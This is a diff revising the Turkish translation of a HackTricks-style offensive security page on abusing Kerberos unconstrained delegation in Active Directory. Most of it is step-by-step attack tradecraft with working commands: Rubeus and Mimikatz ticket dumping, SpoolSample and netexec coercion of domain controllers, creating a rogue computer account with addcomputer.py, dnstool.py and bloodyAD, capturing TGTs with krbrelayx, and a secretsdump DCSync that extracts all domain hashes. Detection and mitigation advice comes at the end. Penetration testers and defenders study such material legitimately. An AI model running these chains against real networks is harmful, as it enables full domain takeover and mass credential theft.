@@ -1,14 +1,14 @@
-# Unconstrained Delegation
+# <span class="translation-source-anchor" id="unconstrained-delegation"></span>Kısıtlanmamış Yetkilendirme
 
 {{#include ../../banners/hacktricks-training.md}}
 
-## Unconstrained delegation
+## <span class="translation-source-anchor" id="unconstrained-delegation-1"></span>Kısıtlanmamış yetkilendirme
 
-Bu, Domain Administrator'ın domain içindeki herhangi bir **Computer** için etkinleştirebileceği bir özelliktir. Bundan sonra, bir **user** bu Computer'da **oturum açtığında**, kullanıcının **TGT'sinin bir kopyası** DC tarafından sağlanan **TGS'nin içine gönderilir** ve **LSASS belleğine kaydedilir**. Dolayısıyla makinede Administrator ayrıcalıklarına sahipseniz, **ticket'ları dump edebilir ve kullanıcıları** herhangi bir makinede **taklit edebilirsiniz**.
+Bu, bir Etki Alanı Yöneticisinin etki alanındaki herhangi bir **Bilgisayar** için ayarlayabileceği bir özelliktir. Ardından, bir **kullanıcı Bilgisayarda oturum açtığında** , bu kullanıcının **TGT'sinin bir kopyası** , DC tarafından sağlanan **TGS'nin içinde gönderilir** ve **LSASS belleğine kaydedilir**. Dolayısıyla, makinede Yönetici ayrıcalıklarınız varsa **biletleri dökebilir ve kullanıcıların kimliğine bürünebilirsiniz** .
 
-Yani "Unconstrained Delegation" özelliği etkinleştirilmiş bir Computer'da bir domain admin oturum açarsa ve bu makinede local admin ayrıcalıklarına sahipseniz, ticket'ı dump edip Domain Admin'i istediğiniz yerde taklit edebilirsiniz (domain privesc).
+Etki alanı yöneticisi, "Kısıtlanmamış Yetkilendirme" özelliği etkin olan bir Bilgisayarda oturum açarsa ve o makinede yerel yönetici ayrıcalıklarınız varsa bileti dökebilir ve Etki Alanı Yöneticisinin kimliğine her yerde bürünebilirsiniz (etki alanında ayrıcalık yükseltme).
 
-[**userAccountControl**](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) niteliğinin [**ADS_UF_TRUSTED_FOR_DELEGATION**](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) içerip içermediğini kontrol ederek bu niteliğe sahip **Computer** nesnelerini **bulabilirsiniz**. Bunu ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’ LDAP filtresiyle yapabilirsiniz; powerview de bunu kullanır:
+[userAccountControl](<https://msdn.microsoft.com/en-us/library/ms680832(v=vs.85).aspx>) özniteliğinin [ADS_UF_TRUSTED_FOR_DELEGATION](<https://msdn.microsoft.com/en-us/library/aa772300(v=vs.85).aspx>) içerip içermediğini denetleyerek bu özniteliğe sahip **Bilgisayar nesnelerini bulabilirsiniz** . Bunu, powerview'in kullandığı ‘(userAccountControl:1.2.840.113556.1.4.803:=524288)’ LDAP filtresiyle yapabilirsiniz:
 
 ```bash
 # List unconstrained computers
@@ -32,43 +32,43 @@ Rubeus.exe dump
 Rubeus.exe monitor /interval:10 [/filteruser:<username>] #Check every 10s for new TGTs
 ```
 
-Administrator'ın (veya kurban kullanıcının) ticket'ını **Mimikatz** ya da [**Pass the Ticket**](pass-the-ticket.md) için **Rubeus kullanarak** belleğe yükleyin.\
+Yöneticinin (veya kurban kullanıcının) biletini **Mimikatz** ile belleğe yükleyin ya da **Rubeus ile** [**Bileti Aktar**](pass-the-ticket.md).\
 Daha fazla bilgi: [https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)<sup>[[2]](#references)</sup>\
-[**ired.team'de Unconstrained delegation hakkında daha fazla bilgi.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
+[**ired.team'de kısıtlanmamış yetkilendirme hakkında daha fazla bilgi.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)<sup>[[2]](#references)[[3]](#references)</sup>
 
-### **Kimlik Doğrulamayı Zorlama**
+### <span class="translation-source-anchor" id="force-authentication"></span>**Kimlik Doğrulamaya Zorlama**
 
-Bir saldırgan **"Unconstrained Delegation" için izin verilen bir bilgisayarı ele geçirebilirse**, bir **Print server'ı kandırarak** sunucu belleğine bir TGT kaydedip bu sunucuya karşı **otomatik olarak oturum açmasını** sağlayabilir.\
-Ardından saldırgan, Print server bilgisayar hesabının kimliğine bürünmek için **Pass the Ticket saldırısı** gerçekleştirebilir.
+Bir saldırgan, **"Kısıtlanmamış Yetkilendirme" için izin verilen bir bilgisayarı ele geçirebilirse**, bir **Yazdırma sunucusunu** , sunucunun belleğine **bir TGT kaydederek** ona karşı **otomatik olarak oturum açmaya** **kandırabilir** \
+Ardından saldırgan, yazdırma sunayısının bilgisayar hesabının kimliğine **bürünmek için Bileti Aktar saldırısı** gerçekleştirebilir.
 
-Bir print server'ın herhangi bir makineye karşı oturum açmasını sağlamak için [**SpoolSample**](https://github.com/leechristensen/SpoolSample) kullanabilirsiniz:
+Bir yazdırma sunucusunun herhangi bir makinede oturum açmasını sağlamak için [**SpoolSample**](https://github.com/leechristensen/SpoolSample) kullanabilirsiniz:
 
 ```bash
 .\SpoolSample.exe <printmachine> <unconstrinedmachine>
 ```
 
-TGT bir domain controller'dan geliyorsa, [**DCSync attack**](acl-persistence-abuse/index.html#dcsync) gerçekleştirebilir ve DC'deki tüm hash'leri elde edebilirsiniz.\
-[**Bu attack hakkında daha fazla bilgi için ired.team'e bakın.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
+TGT bir etki alanı denetleyicisinden geliyorsa [**DCSync saldırısı**](acl-persistence-abuse/index.html#dcsync) gerçekleştirip DC'deki tüm karma değerleri elde edebilirsiniz.\
+[**Bu saldırı hakkında ired.team'de daha fazla bilgi.**](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)<sup>[[10]](#references)</sup>
 
-**Bir kimlik doğrulamayı zorlamanın** diğer yollarını burada bulabilirsiniz:
+**Kimlik doğrulamaya zorlamanın** diğer yollarını burada bulabilirsiniz:
 
 
 {{#ref}}
 printers-spooler-service-abuse.md
 {{#endref}}
 
-Kurbanın **Kerberos** ile unconstrained-delegation host'unuzda kimlik doğrulaması yapmasını sağlayan diğer tüm coercion primitive'ler de işe yarar. Modern ortamlarda bu, hangi RPC yüzeyine erişilebildiğine bağlı olarak klasik PrinterBug akışını genellikle **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** veya **WebClient/WebDAV** tabanlı coercion ile değiştirmek anlamına gelir.
+Kurbanın kısıtlanmamış yetkilendirme ana makinenizde **Kerberos** ile kimlik doğrulaması yapmasını sağlayan diğer tüm zorlama yöntemleri de işe yarar. Modern ortamlarda bu, genellikle klasik PrinterBug akışını, erişilebilir RPC arabirimine bağlı olarak **PetitPotam**, **DFSCoerce**, **ShadowCoerce**, **MS-EVEN** veya **WebClient/WebDAV** tabanlı zorlama yöntemleriyle değiştirmek anlamına gelir.
 
-### Unconstrained delegation ile bir user/service account'u kötüye kullanma
+### <span class="translation-source-anchor" id="abusing-a-userservice-account-with-unconstrained-delegation"></span>Kısıtlanmamış yetkilendirmeye sahip kullanıcı/hizmet hesabını kötüye kullanma
 
-Unconstrained delegation **yalnızca computer object'lerle sınırlı değildir**. Bir **user/service account** da `TRUSTED_FOR_DELEGATION` olarak yapılandırılabilir. Bu senaryoda pratik gereklilik, hesabın sahip olduğu bir **SPN** için Kerberos service ticket'ları almasıdır.
+Kısıtlanmamış yetkilendirme **yalnızca bilgisayar nesneleriyle sınırlı değildir**. Bir **kullanıcı/hizmet hesabı** da `TRUSTED_FOR_DELEGATION` olarak yapılandırılabilir. Bu senaryoda pratik gereklilik, hesabın **sahibi olduğu bir SPN** için Kerberos hizmet biletleri almasıdır.
 
-Bu, çok yaygın 2 saldırı yolunu ortaya çıkarır:
+Bu, çok yaygın 2 saldırı yoluna yol açar:
 
-1. Unconstrained-delegation **user account**'unun parolasını/hash'ini ele geçirir, ardından aynı hesaba **bir SPN eklersiniz**.
-2. Hesabın zaten bir veya daha fazla SPN'si vardır, ancak bunlardan biri **artık kullanılmayan veya devre dışı bırakılmış bir hostname'e** işaret eder; eksik **DNS A record**'unu yeniden oluşturmak, SPN kümesini değiştirmeden kimlik doğrulama akışını ele geçirmek için yeterlidir.<sup>[[8]](#references)</sup>
+1. Kısıtlanmamış temsilci atamasına sahip **kullanıcı hesabının** parolasını/hash'ini ele geçirir, ardından aynı hesaba **bir SPN eklersiniz** .
+2. Hesapta zaten bir veya daha fazla SPN vardır, ancak bunlardan biri **eski/kullanımdan kaldırılmış bir ana bilgisayar adına** işaret eder; eksik **DNS A kaydını** yeniden oluşturmak, SPN kümesini değiştirmeden kimlik doğrulama akışını ele geçirmek için yeterlidir.<sup>[[8]](#references)</sup>
 
-Asgari Linux akışı:
+Linux'ta temel akış:
 
 ```bash
 # 1) Find unconstrained-delegation users and their SPNs
@@ -96,26 +96,26 @@ KRB5CCNAME=DC1\\$@<DOMAIN_FQDN>_krbtgt@<DOMAIN_FQDN>.ccache \
   secretsdump.py -k -no-pass -just-dc <DOMAIN_FQDN>/ -dc-ip <DC_IP>
 ```
 
-Notlar:
+Notes:
 
-- Bu, özellikle unconstrained principal bir **service account** olduğunda ve yalnızca kimlik bilgilerine sahip olup domain'e katılmış bir host üzerinde code execution elde edemediğinizde kullanışlıdır.
-- Hedef kullanıcıda zaten bir **stale SPN** varsa, ilgili **DNS record**'u yeniden oluşturmak AD'ye yeni bir SPN yazmaktan daha az dikkat çekici olabilir.
-- Linux odaklı güncel tradecraft; `addspn.py`, `dnstool.py`, `krbrelayx.py` ve bir coercion primitive kullanır. Zinciri tamamlamak için bir Windows host'a dokunmanız gerekmez.
+- Bu, kısıtlanmamış temsilci ataması olan asıl hesap bir **hizmet hesabıysa** ve etki alanına katılmış bir ana bilgisayarda kod çalıştırma yetkiniz değil de yalnızca hesap kimlik bilgileri varsa özellikle kullanışlıdır.
+- Hedef kullanıcının zaten **eski bir SPN'si** varsa, karşılık gelen **DNS kaydını** yeniden oluşturmak, AD'ye yeni bir SPN yazmaktan daha az dikkat çekici olabilir.
+- Linux odaklı güncel saldırı yöntemlerinde `addspn.py`, `dnstool.py`, `krbrelayx.py` ve bir kimlik doğrulamaya zorlama yöntemi kullanılır; zinciri tamamlamak için bir Windows ana bilgisayarına dokunmanız gerekmez.
 
-### Saldırganın oluşturduğu bir computer ile Unconstrained Delegation'ı kötüye kullanma
+### <span class="translation-source-anchor" id="abusing-unconstrained-delegation-with-an-attacker-created-computer"></span>Saldırganın oluşturduğu bir bilgisayarla Kısıtlanmamış Temsilci Atamasını Kötüye Kullanma
 
-Modern domain'lerde genellikle `MachineAccountQuota > 0` bulunur (varsayılan 10); bu, kimliği doğrulanmış herhangi bir principal'ın en fazla N computer object oluşturmasına olanak tanır. Ayrıca `SeEnableDelegationPrivilege` token privilege'ına (veya eşdeğer haklara) sahipseniz, yeni oluşturduğunuz computer'ı unconstrained delegation için trusted olacak şekilde ayarlayabilir ve ayrıcalıklı sistemlerden gelen TGT'leri ele geçirebilirsiniz.<sup>[[1]](#references)</sup>
+Modern etki alanlarında çoğunlukla `MachineAccountQuota > 0` (varsayılan 10) bulunur; bu, kimliği doğrulanmış tüm asıl hesapların en fazla N bilgisayar nesnesi oluşturmasına olanak tanır. `SeEnableDelegationPrivilege` belirteci ayrıcalığına (veya eşdeğer haklara) da sahipseniz, yeni oluşturulan bilgisayarı kısıtlanmamış temsilci atamasına güvenecek şekilde ayarlayabilir ve ayrıcalıklı sistemlerden gelen TGT'leri toplayabilirsiniz.<sup>[[1]](#references)</sup>
 
 Üst düzey akış:
 
-1) Kontrolünüzde olan bir computer oluşturun
+1) Denetiminizde olan bir bilgisayar oluşturun
 
 ```bash
 # Impacket addcomputer.py (any authenticated user if MachineAccountQuota > 0)
 addcomputer.py -computer-name <FAKEHOST> -computer-pass '<Strong.Passw0rd>' -dc-ip <DC_IP> <DOMAIN>/<USER>:'<PASS>'
 ```
 
-2) Sahte hostname'in etki alanı içinde çözümlenebilir olmasını sağlayın
+2) Sahte ana bilgisayar adını etki alanı içinde çözümlenebilir hâle getirin
 
 ```bash
 # krbrelayx dnstool.py - add an A record for the host FQDN to point to your listener IP
@@ -124,7 +124,7 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
   -dns-ip <DC_IP> <DC_FQDN>
 ```
 
-3) Saldırganın kontrolündeki bilgisayarda Unconstrained Delegation'ı etkinleştir
+3) Saldırganın denetimindeki bilgisayarda Kısıtlanmamış Temsilci Atamasını etkinleştirin
 
 ```bash
 # Requires SeEnableDelegationPrivilege (commonly held by domain admins or delegated admins)
@@ -132,9 +132,9 @@ python3 dnstool.py -u '<DOMAIN>\\<FAKEHOST>$' -p '<Strong.Passw0rd>' \
 bloodyAD -d <DOMAIN_FQDN> -u <USER> -p '<PASS>' --host <DC_FQDN> add uac '<FAKEHOST>$' -f TRUSTED_FOR_DELEGATION
 ```
 
-Neden işe yarar: unconstrained delegation ile delegation etkin bir bilgisayardaki LSA, gelen TGT'leri önbelleğe alır. Bir DC'yi veya ayrıcalıklı bir sunucuyu sahte host'unuza kimlik doğrulaması yapması için kandırırsanız, makine TGT'si depolanır ve dışa aktarılabilir.
+İşe yaramasının nedeni: Kısıtlanmamış temsilci atamasında, temsilci ataması etkinleştirilmiş bilgisayardaki LSA gelen TGT'leri önbelleğe alır. Bir DC'yi veya ayrıcalıklı sunucuyu sahte ana bilgisayarınıza kimlik doğrulaması yapmaya kandırırsanız, makinenin TGT'si saklanır ve dışa aktarılabilir.
 
-4) krbrelayx'i export modunda başlatın ve Kerberos materyalini hazırlayın
+4) Dışa aktarma modunda krbrelayx'i başlatın ve Kerberos materyalini hazırlayın
 
 ```bash
 # Older labs often use RC4/NT hashes, but modern domains frequently negotiate AES for machine accounts.
@@ -145,7 +145,7 @@ python3 krbrelayx.py --aesKey <AES256_KEY> -dc-ip <DC_IP>
 python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SALT>' -dc-ip <DC_IP>
 ```
 
-5) DC'yi/sunucuları sahte hostunuza kimlik doğrulaması yapmaya zorlayın
+5) DC'yi/sunucuları sahte ana bilgisayarınıza kimlik doğrulaması yapmaya zorlayın
 
 ```bash
 # netexec (CME fork) coerce_plus module supports multiple coercion vectors
@@ -153,14 +153,14 @@ python3 krbrelayx.py --krbpass '<Strong.Passw0rd>' --krbsalt '<CASE_SENSITIVE_SA
 netexec smb <DC_FQDN> -u '<FAKEHOST>$' -p '<Strong.Passw0rd>' -M coerce_plus -o LISTENER=<FAKEHOST>.<DOMAIN_FQDN> METHOD=PrinterBug
 ```
 
-krbrelayx, bir makine kimlik doğrulaması yaptığında ccache dosyalarını kaydeder. Örneğin:
+Bir makine kimlik doğrulaması yaptığında krbrelayx ccache dosyalarını kaydeder. Örneğin:
 
 ```
 Got ticket for DC1$@DOMAIN.TLD [krbtgt@DOMAIN.TLD]
 Saving ticket in DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache
 ```
 
-6) DCSync gerçekleştirmek için ele geçirilen DC makinesinin TGT'sini kullanın.
+6) DCSync işlemini gerçekleştirmek için ele geçirilen DC makine TGT'sini kullanın
 
 ```bash
 # Create a krb5.conf for the realm (netexec helper)
@@ -178,36 +178,36 @@ KRB5CCNAME=DC1$@DOMAIN.TLD_krbtgt@DOMAIN.TLD.ccache \
 
 Notlar ve gereksinimler:
 
-- `MachineAccountQuota > 0`, ayrıcalıksız kullanıcıların computer oluşturmasına olanak tanır; aksi durumda açıkça verilmiş haklara ihtiyacınız vardır.
-- Bir computer üzerinde `TRUSTED_FOR_DELEGATION` ayarlamak için `SeEnableDelegationPrivilege` (veya domain admin) gerekir.
-- DC'nin FQDN üzerinden fake host'unuza erişebilmesi için ad çözümlemesinin (DNS A kaydı) doğru olduğundan emin olun.
-- Coercion için kullanılabilir bir vektör gerekir (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN vb.). Mümkünse bunları DC'lerde devre dışı bırakın.
-- Victim hesabı **"Account is sensitive and cannot be delegated"** olarak işaretlenmişse veya **Protected Users** üyesiyse, iletilen TGT service ticket'e eklenmez; bu nedenle bu zincir yeniden kullanılabilir bir TGT sağlamaz.<sup>[[9]](#references)</sup>
-- Kimlik doğrulaması yapan client/server üzerinde **Credential Guard** etkinse, Windows **Kerberos unconstrained delegation** özelliğini engeller. Bu durum, operatör açısından geçerli görünen coercion yollarının başarısız olmasına neden olabilir.
+- `MachineAccountQuota > 0` ayrıcalıksız kullanıcıların bilgisayar oluşturmasını sağlar; aksi takdirde açıkça verilmiş haklara ihtiyacınız vardır.
+- Bir bilgisayarda `TRUSTED_FOR_DELEGATION` ayarlamak için `SeEnableDelegationPrivilege` (veya etki alanı yöneticisi yetkisi) gerekir.
+- DC'nin FQDN ile erişebilmesi için sahte ana bilgisayarınıza ad çözümlemesi (DNS A kaydı) sağlandığından emin olun.
+- Kimlik doğrulamaya zorlama için kullanılabilir bir yöntem gerekir (PrinterBug/MS-RPRN, EFSRPC/PetitPotam, DFSCoerce, MS-EVEN vb.). Mümkünse bunları DC'lerde devre dışı bırakın.
+- Kurban hesabı **"Hesap hassastır ve devredilemez"** olarak işaretlenmişse veya **Protected Users** grubunun üyesiyse, iletilen TGT hizmet biletine eklenmez; dolayısıyla bu zincir yeniden kullanılabilir bir TGT sağlamaz.<sup>[[9]](#references)</sup>
+- Kimlik doğrulayan istemci/sunucuda **Credential Guard** etkinse Windows, **Kerberos kısıtlanmamış yetkilendirmeyi** engeller; bu da operatör açısından geçerli olabilecek zorlama yollarının başarısız olmasına neden olabilir.
 
-Tespit ve hardening fikirleri:
+Algılama ve güvenliği güçlendirme önerileri:
 
-- UAC `TRUSTED_FOR_DELEGATION` ayarlandığında Event ID 4741 (computer hesabı oluşturuldu) ve 4742/4738 (computer/user hesabı değiştirildi) için uyarı oluşturun.
-- Domain zone içinde olağandışı DNS A kaydı eklemelerini izleyin.
-- Beklenmeyen host'lardan gelen 4768/4769 olaylarındaki artışları ve DC'lerin DC olmayan host'larda kimlik doğrulaması yapmasını izleyin.
-- `SeEnableDelegationPrivilege` yetkisini mümkün olan en az sayıda kullanıcıya verin, mümkün olduğunda `MachineAccountQuota=0` olarak ayarlayın ve DC'lerde Print Spooler'ı devre dışı bırakın. LDAP signing ve channel binding uygulayın.
+- UAC `TRUSTED_FOR_DELEGATION` ayarlandığında, Olay Kimliği 4741 (bilgisayar hesabı oluşturuldu) ve 4742/4738 (bilgisayar/kullanıcı hesabı değiştirildi) için uyarı oluşturun.
+- Etki alanı bölgesine olağandışı DNS A kaydı eklenip eklenmediğini izleyin.
+- Beklenmeyen ana makinelerden gelen 4768/4769 olaylarındaki artışları ve DC olmayan ana makinelere yapılan DC kimlik doğrulamalarını izleyin.
+- `SeEnableDelegationPrivilege` ayrıcalığını mümkün olduğunca az sayıda hesaba verin, uygulanabilir olduğunda `MachineAccountQuota=0` ayarını yapın ve DC'lerde Print Spooler'ı devre dışı bırakın. LDAP imzalamayı ve kanal bağlamayı zorunlu kılın.
 
-### Mitigation
+### <span class="translation-source-anchor" id="mitigation"></span>Azaltma
 
-- DA/Admin oturum açma işlemlerini belirli servislerle sınırlandırın.
-- Ayrıcalıklı hesaplarda "Account is sensitive and cannot be delegated" seçeneğini ayarlayın.
+- DA/Admin oturum açmalarını belirli hizmetlerle sınırlayın
+- Ayrıcalıklı hesaplar için "Hesap hassastır ve devredilemez" ayarını yapın.
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [HTB: Delegate — SYSVOL kimlik bilgileri → Targeted Kerberoast → Unconstrained Delegation → DA için DCSync](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
+- [1] [HTB: Delegate — SYSVOL kimlik bilgileri → Hedefli Kerberoast → Kısıtlanmamış Yetkilendirme → DA için DCSync](https://0xdf.gitlab.io/2025/09/12/htb-delegate.html)
 - [2] [harmj0y – S4U2Pwnage](https://www.harmj0y.net/blog/activedirectory/s4u2pwnage/)
-- [3] [ired.team – Kısıtlanmamış delegation üzerinden domain'in ele geçirilmesi](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
+- [3] [ired.team – Kısıtlanmamış yetkilendirme yoluyla etki alanının ele geçirilmesi](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-unrestricted-kerberos-delegation)
 - [4] [krbrelayx](https://github.com/dirkjanm/krbrelayx)
 - [5] [Impacket addcomputer.py](https://github.com/fortra/impacket)
 - [6] [BloodyAD](https://github.com/CravateRouge/bloodyAD)
-- [7] [netexec (CME fork)](https://github.com/Pennyw0rth/NetExec)
-- [8] [Praetorian – Active Directory'de Unconstrained Delegation](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
-- [9] [Microsoft Learn – Protected Users Security Group](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
-- [10] [ired.team – DC print server ve Kerberos delegation üzerinden domain'in ele geçirilmesi](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
+- [7] [netexec (CME çatalı)](https://github.com/Pennyw0rth/NetExec)
+- [8] [Praetorian – Active Directory'de Kısıtlanmamış Yetkilendirme](https://www.praetorian.com/blog/unconstrained-delegation-active-directory/)
+- [9] [Microsoft Learn – Protected Users güvenlik grubu](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/protected-users-security-group)
+- [10] [ired.team – DC yazdırma sunucusu ve Kerberos yetkilendirmesi yoluyla etki alanının ele geçirilmesi](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/domain-compromise-via-dc-print-server-and-kerberos-delegation)
 
 {{#include ../../banners/hacktricks-training.md}}
